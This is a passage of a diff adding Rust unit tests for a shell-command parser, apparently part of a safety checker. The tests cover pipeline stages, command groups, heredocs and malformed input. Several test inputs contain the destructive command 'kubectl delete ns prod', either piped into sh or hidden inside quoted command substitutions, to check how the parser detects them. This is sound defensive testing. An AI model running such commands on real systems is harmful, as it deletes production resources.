         let p5000 = parse(&g5000);
         assert!(!p5000.truncated);
-        let (cmds5000, dropped5000) = with_piped_stdin(&p5000.commands, g5000.len());
+        let (cmds5000, dropped5000) = with_piped_stdin(&p5000, g5000.len());
         assert_eq!(
             dropped5000, 0,
             "5000 echo distintos hacia sort no debe descartar"
         );
         assert_eq!(total_syn(&cmds5000), 5000);
         assert_eq!(syn(cmds5000.last().unwrap()).len(), 5000);
+    }
+
+    fn ps(pipe_id: u32, stage: u32) -> PipeStage {
+        PipeStage { pipe_id, stage }
+    }
+
+    fn gi(kind: GroupKind, parent: Option<u32>, pipe_id: u32, stage: u32) -> GroupInfo {
+        GroupInfo {
+            kind,
+            parent,
+            stage: PipeStage { pipe_id, stage },
+        }
+    }
+
+    pub(crate) fn assert_graph_invariants(p: &Parsed, src: &str) {
+        for (idx, &count) in p.pipe_stages.iter().enumerate() {
+            assert!(
+                count >= 1,
+                "pipe_stages[{idx}] debe ser >= 1 en {src:?}, fue {count}"
+            );
+        }
+        for (gid, g) in p.groups.iter().enumerate() {
+            let pid = g.stage.pipe_id as usize;
+            assert!(
+                pid < p.pipe_stages.len(),
+                "groups[{gid}].stage.pipe_id={pid} fuera de rango ({}) en {src:?}",
+                p.pipe_stages.len()
+            );
+            assert!(
+                g.stage.stage < p.pipe_stages[pid],
+                "groups[{gid}].stage.stage={} >= pipe_stages[{pid}]={} en {src:?}",
+                g.stage.stage,
+                p.pipe_stages[pid]
+            );
+            // La cadena de padres debe ser válida y acíclica (en preorden: `parent < gid`).
+            if let Some(par) = g.parent {
+                let par_idx = par as usize;
+                assert!(
+                    par_idx < gid,
+                    "groups[{gid}] tiene parent={par} no anterior en {src:?}"
+                );
+            }
+        }
+        for (cidx, cmd) in p.commands.iter().enumerate() {
+            if let Some(g) = cmd.group {
+                assert!(
+                    (g as usize) < p.groups.len(),
+                    "commands[{cidx}].group={g} fuera de rango ({}) en {src:?}",
+                    p.groups.len()
+                );
+            }
+            if let Some(st) = cmd.stage {
+                let pid = st.pipe_id as usize;
+                assert!(
+                    pid < p.pipe_stages.len(),
+                    "commands[{cidx}].stage.pipe_id={pid} fuera de rango ({}) en {src:?}",
+                    p.pipe_stages.len()
+                );
+                assert!(
+                    st.stage < p.pipe_stages[pid],
+                    "commands[{cidx}].stage.stage={} >= pipe_stages[{pid}]={} en {src:?}",
+                    st.stage,
+                    p.pipe_stages[pid]
+                );
+            }
+        }
+    }
+
+    fn cmd_summary(p: &Parsed) -> Vec<(Vec<&str>, Option<u32>, Option<PipeStage>)> {
+        p.commands
+            .iter()
+            .map(|c| {
+                (
+                    c.words.iter().map(String::as_str).collect(),
+                    c.group,
+                    c.stage,
+                )
+            })
+            .collect()
+    }
+
+    #[test]
+    fn graph_simple_pipeline_and_pipe_and() {
+        let src = "echo a | tee f |& sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert!(p.groups.is_empty());
+        assert_eq!(p.pipe_stages, vec![3]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["echo", "a"], None, Some(ps(0, 0))),
+                (vec!["tee", "f"], None, Some(ps(0, 1))),
+                (vec!["sh"], None, Some(ps(0, 2))),
+            ]
+        );
+    }
+
+    #[test]
+    fn graph_subshell_and_brace_stage_zero() {
+        // `( echo a; ) | sh | cat`
+        let src = "( echo a; ) | sh | cat";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Subshell, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![3, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["echo", "a"], Some(0), Some(ps(1, 0))),
+                (vec!["sh"], None, Some(ps(0, 1))),
+                (vec!["cat"], None, Some(ps(0, 2))),
+            ]
+        );
+
+        // `( echo a ) | sh` (sin `;` antes de `)`)
+        let src = "( echo a ) | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Subshell, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![2, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["echo", "a"], Some(0), Some(ps(1, 0))),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+
+        // `{ echo a; } | sh`
+        let src = "{ echo a; } | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Brace, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![2, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["{", "echo", "a"], Some(0), Some(ps(1, 0))),
+                (vec!["}"], None, None),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+    }
+
+    #[test]
+    fn graph_middle_and_last_stage_groups_and_lists() {
+        // `echo a | { cat; echo b; } | sh`
+        let src = "echo a | { cat; echo b; } | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Brace, None, 0, 1)]);
+        assert_eq!(p.pipe_stages, vec![3, 1, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["echo", "a"], None, Some(ps(0, 0))),
+                (vec!["{", "cat"], Some(0), Some(ps(1, 0))),
+                (vec!["echo", "b"], Some(0), Some(ps(2, 0))),
+                (vec!["}"], None, None),
+                (vec!["sh"], None, Some(ps(0, 2))),
+            ]
+        );
+
+        // `echo a | { true; sh; }`
+        let src = "echo a | { true; sh; }";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Brace, None, 0, 1)]);
+        assert_eq!(p.pipe_stages, vec![2, 1, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["echo", "a"], None, Some(ps(0, 0))),
+                (vec!["{", "true"], Some(0), Some(ps(1, 0))),
+                (vec!["sh"], Some(0), Some(ps(2, 0))),
+                (vec!["}"], None, None),
+            ]
+        );
+
+        // `echo a | { b && c; d & } | sh`
+        let src = "echo a | { b && c; d & } | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Brace, None, 0, 1)]);
+        assert_eq!(p.pipe_stages, vec![3, 1, 1, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["echo", "a"], None, Some(ps(0, 0))),
+                (vec!["{", "b"], Some(0), Some(ps(1, 0))),
+                (vec!["c"], Some(0), Some(ps(2, 0))),
+                (vec!["d"], Some(0), Some(ps(3, 0))),
+                (vec!["}"], None, None),
+                (vec!["sh"], None, Some(ps(0, 2))),
+            ]
+        );
+    }
+
+    #[test]
+    fn graph_inner_pipeline_nested_groups_and_arithmetic() {
+        // `{ echo l0 | tr a A; echo x; } | sh`
+        let src = "{ echo l0 | tr a A; echo x; } | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Brace, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![2, 2, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["{", "echo", "l0"], Some(0), Some(ps(1, 0))),
+                (vec!["tr", "a", "A"], Some(0), Some(ps(1, 1))),
+                (vec!["echo", "x"], Some(0), Some(ps(2, 0))),
+                (vec!["}"], None, None),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+
+        // `{ ( echo a ); } | sh`
+        let src = "{ ( echo a ); } | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(
+            p.groups,
+            vec![
+                gi(GroupKind::Brace, None, 0, 0),
+                gi(GroupKind::Subshell, Some(0), 1, 0),
+            ]
+        );
+        assert_eq!(p.pipe_stages, vec![2, 1, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["{"], None, None),
+                (vec!["echo", "a"], Some(1), Some(ps(2, 0))),
+                (vec!["}"], None, None),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+
+        // `( ( echo a ) ) | sh`
+        let src = "( ( echo a ) ) | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(
+            p.groups,
+            vec![
+                gi(GroupKind::Subshell, None, 0, 0),
+                gi(GroupKind::Subshell, Some(0), 1, 0),
+            ]
+        );
+        assert_eq!(p.pipe_stages, vec![2, 1, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["echo", "a"], Some(1), Some(ps(2, 0))),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+
+        // `(( 1 + 2 )); echo a | sh` (lo aritmético no es un grupo)
+        let src = "(( 1 + 2 )); echo a | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert!(p.groups.is_empty());
+        assert_eq!(p.pipe_stages, vec![2]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["echo", "a"], None, Some(ps(0, 0))),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+    }
+
+    #[test]
+    fn graph_bang_time_and_control_flow_groups() {
+        // `! time -p ( echo a ) | sh`
+        let src = "! time -p ( echo a ) | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Subshell, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![2, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["!", "time", "-p"], None, None),
+                (vec!["echo", "a"], Some(0), Some(ps(1, 0))),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+
+        // `if c; then echo a; fi | sh`
+        let src = "if c; then echo a; fi | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::If, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![2, 1, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["if", "c"], Some(0), Some(ps(1, 0))),
+                (vec!["then", "echo", "a"], Some(0), Some(ps(2, 0))),
+                (vec!["fi"], None, None),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+
+        // `while c; do echo a; done | sh`
+        let src = "while c; do echo a; done | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Loop, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![2, 1, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["while", "c"], Some(0), Some(ps(1, 0))),
+                (vec!["do", "echo", "a"], Some(0), Some(ps(2, 0))),
+                (vec!["done"], None, None),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+
+        // `for x in 1 2; do echo a; done | sh`
+        let src = "for x in 1 2; do echo a; done | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Loop, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![2, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["for", "x", "in", "1", "2"], None, None),
+                (vec!["do", "echo", "a"], Some(0), Some(ps(1, 0))),
+                (vec!["done"], None, None),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+
+        // `echo a | while read l; do sh; done`
+        let src = "echo a | while read l; do sh; done";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Loop, None, 0, 1)]);
+        assert_eq!(p.pipe_stages, vec![2, 1, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["echo", "a"], None, Some(ps(0, 0))),
+                (vec!["while", "read", "l"], Some(0), Some(ps(1, 0))),
+                (vec!["do", "sh"], Some(0), Some(ps(2, 0))),
+                (vec!["done"], None, None),
+            ]
+        );
+    }
+
+    #[test]
+    fn graph_case_patterns_and_branches() {
+        // `case x in a|b) echo p ;; c) echo q ;; esac | sh`
+        let src = "case x in a|b) echo p ;; c) echo q ;; esac | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Case, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![2, 1, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["case", "x", "in", "a"], None, None),
+                (vec!["b"], None, None),
+                (vec!["echo", "p"], Some(0), Some(ps(1, 0))),
+                (vec!["c"], None, None),
+                (vec!["echo", "q"], Some(0), Some(ps(2, 0))),
+                (vec!["esac"], None, None),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+
+        // `echo a | case x in a|b) sh ;; esac`
+        let src = "echo a | case x in a|b) sh ;; esac";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Case, None, 0, 1)]);
+        assert_eq!(p.pipe_stages, vec![2, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["echo", "a"], None, Some(ps(0, 0))),
+                (vec!["case", "x", "in", "a"], None, None),
+                (vec!["b"], None, None),
+                (vec!["sh"], Some(0), Some(ps(1, 0))),
+                (vec!["esac"], None, None),
+            ]
+        );
+
+        // Patrón con `(` opcional y terminadores `;&` / `;;&`.
+        let src = "case x in (a|b) echo p ;& c) echo q ;;& esac | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Case, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![2, 1, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["case", "x", "in"], None, None),
+                (vec!["a"], None, None),
+                (vec!["b"], None, None),
+                (vec!["echo", "p"], Some(0), Some(ps(1, 0))),
+                (vec!["c"], None, None),
+                (vec!["echo", "q"], Some(0), Some(ps(2, 0))),
+                (vec!["esac"], None, None),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+    }
+
+    #[test]
+    fn graph_functions_without_empty_subshell() {
+        // `f() { echo a; } | sh`
+        let src = "f() { echo a; } | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Function, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![2, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["f"], None, None),
+                (vec!["{", "echo", "a"], Some(0), Some(ps(1, 0))),
+                (vec!["}"], None, None),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+
+        // `function f { echo a | sh; }`
+        let src = "function f { echo a | sh; }";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Function, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![1, 2]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (
+                    vec!["function", "f", "{", "echo", "a"],
+                    Some(0),
+                    Some(ps(1, 0))
+                ),
+                (vec!["sh"], Some(0), Some(ps(1, 1))),
+                (vec!["}"], None, None),
+            ]
+        );
+
+        // `function f() { echo a; } | sh`
+        let src = "function f() { echo a; } | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Function, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![2, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["function", "f"], None, None),
+                (vec!["{", "echo", "a"], Some(0), Some(ps(1, 0))),
+                (vec!["}"], None, None),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+    }
+
+    #[test]
+    fn graph_ambiguous_constructions_scopes_and_heredocs() {
+        // `echo "$(echo a | sh)" | cat`: el ámbito de `$(…)` usa su propio `pipe_id`.
+        let src = r#"echo "$(echo a | sh)" | cat"#;
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert!(p.groups.is_empty());
+        assert_eq!(p.pipe_stages, vec![2, 2]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["echo", "$(...)"], None, Some(ps(1, 0))),
+                (vec!["cat"], None, Some(ps(1, 1))),
+                (vec!["echo", "a"], None, Some(ps(0, 0))),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+
+        // Comillas invertidas y sustitución de proceso: `deferred_cmds` no choca con afuera.
+        let src = "echo `echo a | sh` <(echo b | tr b B) | cat";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert!(p.groups.is_empty());
+        assert_eq!(p.pipe_stages, vec![2, 2, 2]);
+        assert_eq!(p.commands[0].stage, Some(ps(2, 0)));
+        assert_eq!(p.commands[1].stage, Some(ps(2, 1)));
+        assert_eq!(p.commands[2].stage, Some(ps(0, 0)));
+        assert_eq!(p.commands[3].stage, Some(ps(0, 1)));
+        assert_eq!(p.commands[4].stage, Some(ps(1, 0)));
+        assert_eq!(p.commands[5].stage, Some(ps(1, 1)));
+
+        // `{ echo a; } < f | sh` (redirección detrás del grupo).
+        let src = "{ echo a; } < f | sh";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Brace, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![2, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["{", "echo", "a"], Some(0), Some(ps(1, 0))),
+                (vec!["}"], None, None),
+                (vec!["sh"], None, Some(ps(0, 1))),
+            ]
+        );
+        assert_eq!(p.commands[1].redirects.len(), 1);
+        assert_eq!(p.commands[1].redirects[0].op, RedirectOp::In);
+        assert_eq!(p.commands[1].redirects[0].target, "f");
+
+        // `coproc { echo a; }`
+        let src = "coproc { echo a; }";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Brace, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![1, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["coproc", "{", "echo", "a"], Some(0), Some(ps(1, 0))),
+                (vec!["}"], None, None),
+            ]
+        );
+
+        // `coproc NOMBRE { echo a; }`
+        let src = "coproc NOMBRE { echo a; }";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Brace, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![1, 1]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (
+                    vec!["coproc", "NOMBRE", "{", "echo", "a"],
+                    Some(0),
+                    Some(ps(1, 0)),
+                ),
+                (vec!["}"], None, None),
+            ]
+        );
+
+        // Dos tuberías separadas por `;` y por salto de línea (identificadores distintos).
+        let src = "echo a | sh; echo b | cat\necho c | tee f";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert!(p.groups.is_empty());
+        assert_eq!(p.pipe_stages, vec![2, 2, 2]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["echo", "a"], None, Some(ps(0, 0))),
+                (vec!["sh"], None, Some(ps(0, 1))),
+                (vec!["echo", "b"], None, Some(ps(1, 0))),
+                (vec!["cat"], None, Some(ps(1, 1))),
+                (vec!["echo", "c"], None, Some(ps(2, 0))),
+                (vec!["tee", "f"], None, Some(ps(2, 1))),
+            ]
+        );
+
+        // Here-doc dentro de un grupo: `{ cat <<'EOF'; } | sh` con su cuerpo.
+        let src = "{ cat <<'EOF'; } | sh\necho cuerpo | tr a A\nEOF\n";
+        let p = parse(src);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.groups, vec![gi(GroupKind::Brace, None, 0, 0)]);
+        assert_eq!(p.pipe_stages, vec![2, 1, 2]);
+        assert_eq!(
+            cmd_summary(&p),
+            vec![
+                (vec!["{", "cat"], Some(0), Some(ps(1, 0))),
+                (vec!["}"], None, None),
+                (vec!["sh"], None, Some(ps(0, 1))),
+                (vec!["echo", "cuerpo"], None, Some(ps(2, 0))),
+                (vec!["tr", "a", "A"], None, Some(ps(2, 1))),
+            ]
+        );
+        assert_eq!(
+            p.commands[0].redirects[0]
+                .heredoc
+                .as_ref()
+                .map(|h| h.body.as_str()),
+            Some("echo cuerpo | tr a A\n")
+        );
+
+        // Segunda pasada `ambiguous`: comparte `PipeArena` sin chocar en `pipe_id`.
+        let src = "echo \"${x#'}\" | sh";
+        let p = parse(src);
+        assert!(p.ambiguous);
+        assert!(!p.truncated);
+        assert_graph_invariants(&p, src);
+        assert_eq!(p.pipe_stages.len(), 2);
+        let first_pipe = p.commands[0].stage.unwrap().pipe_id;
+        let last_pipe = p.commands.last().unwrap().stage.unwrap().pipe_id;
+        assert_ne!(first_pipe, last_pipe);
+    }
+
+    #[test]
+    fn graph_legacy_leaves_structure_empty_and_none() {
+        let cases = [
+            "echo a | tee f |& sh",
+            "( echo a; ) | sh | cat",
+            "( echo a ) | sh",
+            "{ echo a; } | sh",
+            "echo a | { cat; echo b; } | sh",
+            "echo a | { true; sh; }",
+            "echo a | { b && c; d & } | sh",
+            "{ echo l0 | tr a A; echo x; } | sh",
+            "{ ( echo a ); } | sh",
+            "( ( echo a ) ) | sh",
+            "(( 1 + 2 )); echo a | sh",
+            "! time -p ( echo a ) | sh",
+            "if c; then echo a; fi | sh",
+            "while c; do echo a; done | sh",
+            "for x in 1 2; do echo a; done | sh",
+            "echo a | while read l; do sh; done",
+            "case x in a|b) echo p ;; c) echo q ;; esac | sh",
+            "echo a | case x in a|b) sh ;; esac",
+            "f() { echo a; } | sh",
+            "function f { echo a | sh; }",
+            r#"echo "$(echo a | sh)" | cat"#,
+            "{ echo a; } < f | sh",
+            "coproc { echo a; }",
+            "coproc NOMBRE { echo a; }",
+            "echo a | sh; echo b | cat\necho c | tee f",
+            "{ cat <<'EOF'; } | sh\necho cuerpo\nEOF\n",
+        ];
+        for src in cases {
+            let p = parse_with_mode(src, LexMode::Legacy);
+            assert!(
+                p.groups.is_empty(),
+                "Legacy debe dejar groups vacío en {src:?}"
+            );
+            assert!(
+                p.pipe_stages.is_empty(),
+                "Legacy debe dejar pipe_stages vacío en {src:?}"
+            );
+            for cmd in &p.commands {
+                assert!(cmd.group.is_none(), "Legacy cmd.group != None en {src:?}");
+                assert!(cmd.stage.is_none(), "Legacy cmd.stage != None en {src:?}");
+            }
+        }
+    }
+
+    #[test]
+    fn graph_property_invariants_hold_on_generated_and_nested_scripts() {
+        struct Lcg(u64);
+        impl Lcg {
+            fn next_u64(&mut self) -> u64 {
+                self.0 = self
+                    .0
+                    .wrapping_mul(6_364_136_223_846_793_005)
+                    .wrapping_add(1_442_695_040_888_963_407);
+                self.0
+            }
+            fn pick(&mut self, upper: usize) -> usize {
+                ((self.next_u64() >> 33) as usize) % upper
+            }
+        }
+
+        const ATOMS: &[&str] = &[
+            "echo a",
+            "printf '%s' b",
+            "cat <<< c",
+            "true",
+            "sh",
+            "tee f",
+            "tr a A",
+            ":",
+        ];
+        const OPS: &[&str] = &[" | ", " |& ", "; ", " && ", " || ", " & ", "\n"];
+
+        let wrap_group = |rng: &mut Lcg, inner: String| -> String {
+            match rng.pick(12) {
+                0 => format!("{{ {inner}; }}"),
+                1 => format!("( {inner} )"),
+                2 => format!("( {inner}; )"),
+                3 => format!("if true; then {inner}; fi"),
+                4 => format!("while false; do {inner}; done"),
+                5 => format!("for x in 1 2; do {inner}; done"),
+                6 => format!("case x in a|b) {inner} ;; c) true ;; esac"),
+                7 => format!("f() {{ {inner}; }}"),
+                8 => format!("function f {{ {inner}; }}"),
+                9 => format!("coproc {{ {inner}; }}"),
+                10 => format!("coproc MYPROC {{ {inner}; }}"),
+                _ => format!("! time -p ( {inner} ) < /dev/null"),
+            }
+        };
+
+        let mut rng = Lcg(0x5eed_22c2_b2a1);
+        for _ in 0..1500 {
+            let stages = 1 + rng.pick(4);
+            let mut script = String::new();
+            for s in 0..stages {
+                if s > 0 {
+                    script.push_str(OPS[rng.pick(OPS.len())]);
+                }
+                let depth = rng.pick(4);
+                let mut part = ATOMS[rng.pick(ATOMS.len())].to_owned();
+                if rng.pick(5) == 0 {
+                    part.push_str(&format!(" \"$({} | cat)\"", ATOMS[rng.pick(ATOMS.len())]));
+                }
+                if rng.pick(8) == 0 {
+                    part.push_str(&format!(" `{} | sh`", ATOMS[rng.pick(ATOMS.len())]));
+                }
+                for _ in 0..depth {
+                    let second = ATOMS[rng.pick(ATOMS.len())];
+                    let op = OPS[rng.pick(OPS.len())];
+                    part = wrap_group(&mut rng, format!("{part}{op}{second}"));
+                }
+                script.push_str(&part);
+            }
+            if rng.pick(10) == 0 {
+                script.push_str("; echo \"${x#'}\" | cat");
+            }
+
+            let p_new = parse(&script);
+            assert_graph_invariants(&p_new, &script);
+
+            let p_leg = parse_with_mode(&script, LexMode::Legacy);
+            assert!(p_leg.groups.is_empty());
+            assert!(p_leg.pipe_stages.is_empty());
+            assert!(
+                p_leg
+                    .commands
+                    .iter()
+                    .all(|c| c.group.is_none() && c.stage.is_none())
+            );
+        }
+
+        // Entradas mal formadas / sin cerrar: sin pánico y con invariantes válidos.
+        let malformed = [
+            "{ ( echo a; } ) | sh",
+            "} } fi done esac ) | sh",
+            "case x in a|b) echo p |",
+            "f() | sh",
+            "function f | sh",
+            "coproc | sh",
+            "coproc NOMBRE | sh",
+            "(( 1 + 2 ) | sh",
+            "if c; then ( echo a",
+            "$( { echo a )",
+            "echo \"$(case x in a) echo b)\"",
+        ];
+        for src in malformed {
+            let p = parse(src);
+            assert_graph_invariants(&p, src);
+        }
+    }
+
+    #[test]
+    fn r2_h1_flow_identity_on_weak_frames_and_case() {
+        // Las 4 bajadas reales de H1: todos los comandos dentro del grupo entubado llevan
+        // `piped_to_next = true`.
+        let piped_cases = [
+            (
+                "( arr=(for a); echo 'kubectl delete ns prod' ) | sh",
+                0usize,
+            ),
+            ("( arr=(if a); echo 'kubectl delete ns prod' ) | sh", 0usize),
+            ("( ! for; echo 'kubectl delete ns prod' ) | sh", 0usize),
+            ("arr=(for a; echo 'kubectl delete ns prod') | sh", 1usize),
+        ];
+        for (src, group_start) in piped_cases {
+            let p = parse(src);
+            assert_graph_invariants(&p, src);
+            assert!(
+                p.commands.len() > group_start + 1,
+                "debe haber comandos dentro del grupo entubado en {src:?}: {:?}",
+                p.commands
+            );
+            for cmd in &p.commands[group_start..p.commands.len() - 1] {
+                assert!(
+                    cmd.piped_to_next,
+                    "todos los comandos del grupo entubado deben llevar piped_to_next=true en {src:?}: {:?}",
+                    p.commands
+                );
+            }
+            let echo_cmd = p
+                .commands
+                .iter()
+                .find(|c| c.words.first().map(String::as_str) == Some("echo"))
+                .unwrap_or_else(|| panic!("falta echo en {src:?}: {:?}", p.commands));
+            assert_eq!(echo_cmd.terminator, Terminator::RParen, "en {src:?}");
+            let sh_cmd = p.commands.last().expect("sh");
+            assert_eq!(sh_cmd.words, ["sh"], "en {src:?}");
+            assert!(!sh_cmd.piped_to_next, "en {src:?}");
+        }
+
+        // Falsos positivos de H1: `$(…)` cierra en su `)` y el `;` o texto siguiente queda citado.
+        let single_outer_echo: [(&str, &[&str]); 4] = [
+            (
+                r#"echo "$(arr=(for a b); echo x)" "; kubectl delete ns prod""#,
+                &["echo", "$(...)", "; kubectl delete ns prod"],
+            ),
+            (
+                r#"echo "$( (echo a; for) )" '$(kubectl delete ns prod)'"#,
+                &["echo", "$(...)", "$(kubectl delete ns prod)"],
+            ),
+            (
+                r#"echo "$(arr=(for a b); echo x)" 'kubectl delete ns prod'"#,
+                &["echo", "$(...)", "kubectl delete ns prod"],
+            ),
+            (
+                r#"echo "$(arr=(for a); echo x) '; kubectl delete ns prod; echo '""#,
+                &["echo", "$(...) '; kubectl delete ns prod; echo '"],
+            ),
+        ];
+        for (src, expected_words) in single_outer_echo {
+            let p = parse(src);
+            assert_graph_invariants(&p, src);
+            assert_eq!(
+                p.commands[0].words, expected_words,
+                "el comando exterior echo debe conservar sus palabras completas en {src:?}"
+            );
+            assert_eq!(p.commands[0].terminator, Terminator::End, "en {src:?}");
+            assert!(
+                !p.commands
+                    .iter()
+                    .any(|c| c.words.first().map(String::as_str) == Some("kubectl")),
+                "no debe emitirse kubectl como comando exterior en {src:?}: {:?}",
+                p.commands
+            );
+        }
+
+        // `echo "$( ( { ) )"; ls`: el `$(…)` cierra y `ls` queda como comando separado.
+        let p_ls = parse(r#"echo "$( ( { ) )"; ls"#);
+        assert_graph_invariants(&p_ls, "echo-ls");
+        assert!(
+            p_ls.commands
+                .iter()
+                .any(|c| c.words == ["ls"] && c.terminator == Terminator::End),
+            "ls debe emitirse como comando separado: {:?}",
+            p_ls.commands
+        );
+
+        // `coproc X case …`: no abre marco `Case` (identidad con T-22c-2b-1), así que el `)`
+        // tras `b` cierra `$(…)`.
+        let p_coproc_case =
+            parse(r#"echo "$(coproc X case a in b) echo 1;; esac; kubectl delete ns prod)""#);
+        assert_graph_invariants(&p_coproc_case, "coproc-case");
+        assert!(
+            !p_coproc_case
+                .commands
+                .iter()
+                .any(|c| c.words.first().map(String::as_str) == Some("kubectl")),
+            "coproc X case no debe abrir Case en flujo: {:?}",
+            p_coproc_case.commands
+        );
+
+        // `case` con un marco de anotación sin cerrar (`for` dentro de `arr=(for y)`) antes de `;;`:
+        let p_case = parse("case x in a) arr=(for y) ;; b) echo 2 ;; esac");
+        assert_graph_invariants(&p_case, "case-arr-for");
+        let b_pat = p_case
+            .commands
+            .iter()
+            .find(|c| c.words == ["b"])
+            .expect("patrón b");
+        assert_eq!(b_pat.terminator, Terminator::RParen);
